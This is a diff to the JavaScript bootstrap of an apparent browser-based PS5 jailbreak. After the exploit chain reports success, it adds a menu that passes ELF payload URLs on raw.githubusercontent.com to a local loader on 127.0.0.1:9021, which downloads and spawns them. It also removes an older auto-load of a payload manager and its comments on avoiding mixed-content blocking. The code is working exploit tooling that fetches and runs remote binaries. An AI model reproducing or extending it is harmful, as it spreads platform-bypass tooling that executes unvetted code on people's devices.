@@ -74,6 +74,50 @@ function load_script(src) {
 }
 //#endregion
 
+//#region Payload picker
+const PAYLOADS = {
+  kstuff:       'https://raw.githubusercontent.com/muhammad10yaser/1423/main/payloads/kstuff1423.elf',
+  shadowmount: 'https://raw.githubusercontent.com/muhammad10yaser/1423/main/payloads/shadowmount.elf',
+};
+
+function send_payload(key) {
+  const url = PAYLOADS[key];
+  if (!url) { logger.error(`picker: unknown payload "${key}"`); return; }
+
+  const dest = 'http://127.0.0.1:9021/?uri=' + encodeURIComponent(url);
+  const status = document.getElementById('picker-status');
+  if (status) status.textContent = `Sending ${key}…`;
+
+  logger.info('');
+  logger.info(`=== Payload picker: sending ${key} ===`);
+  logger.info(`via elfldr: ${dest}`);
+
+  // Top-level navigation to elfldr; it downloads + spawns the ELF.
+  setTimeout(() => { try { window.location.href = dest; } catch (e) {} }, 150);
+}
+
+function show_payload_picker() {
+  try {
+    const el = document.getElementById('payload-picker');
+    const form = document.getElementById('picker-form');
+    if (!el || !form) { logger.error('picker: markup missing'); return; }
+
+    el.hidden = false;
+    set_status('Jailbroken — pick a payload');
+
+    form.addEventListener('submit', (ev) => {
+      ev.preventDefault();
+      const btn = form.querySelector('.picker-send');
+      if (btn) btn.disabled = true;
+      const key = new FormData(form).get('payload');
+      send_payload(String(key));
+    });
+  } catch (e) {
+    logger.error(`picker: show failed — ${(e && e.message) || e}`);
+  }
+}
+//#endregion
+
 //#region Bootstrap
 async function main() {
   await load_script('src/core.js');
@@ -136,28 +180,10 @@ async function main() {
 
   show_success();
   logger.info(`pid = ${result.verdict}`);
+  logger.info('');
+  logger.info('=== Jailbreak complete — choose a payload ===');
 
-  // Chain is done and elfldr is up on 127.0.0.1:9021. Auto-load the Payload
-  // Manager the same way the working button does: a TOP-LEVEL NAVIGATION to
-  // elfldr's ?uri endpoint (NOT XHR -- a navigation to http://127.0.0.1 is not
-  // mixed-content-blocked, so this works from https/GitHub too). elfldr
-  // downloads + spawns pldmgr itself. We wait a moment so elfldr has bound 9021.
-  try {
-    // NOTE: must be an UNCOMPRESSED host. GitHub Pages (and many CDNs) gzip
-    // this .elf (Content-Encoding: gzip), which elfldr's sceHttp fetch cannot
-    // handle -- it mallocs Content-Length (the COMPRESSED size) and reads gzip
-    // bytes, so the ELF is corrupt/truncated. raw.githubusercontent.com serves
-    // it raw: application/octet-stream, real Content-Length, no gzip, 200 direct
-    // (no redirect). Change the owner/repo/branch here if you fork or rename.
-    const pmUrl = 'https://raw.githubusercontent.com/BreadJS/elnino/main/payloads/pldmgr_v0.6.6.elf';
-    const dest = 'http://127.0.0.1:9021/?uri=' + encodeURIComponent(pmUrl);
-    logger.info('');
-    logger.info('=== Jailbreak complete — loading PS5 Payload Manager v0.6.6 now… ===');
-    logger.info(`via elfldr: ${dest}`);
-    setTimeout(() => { try { window.location.href = dest; } catch (e) {} }, 3000);
-  } catch (e) {
-    logger.error(`pldmgr autoload: ${(e && e.message) || e}`);
-  }
+  show_payload_picker();
 }
 //#endregion
 
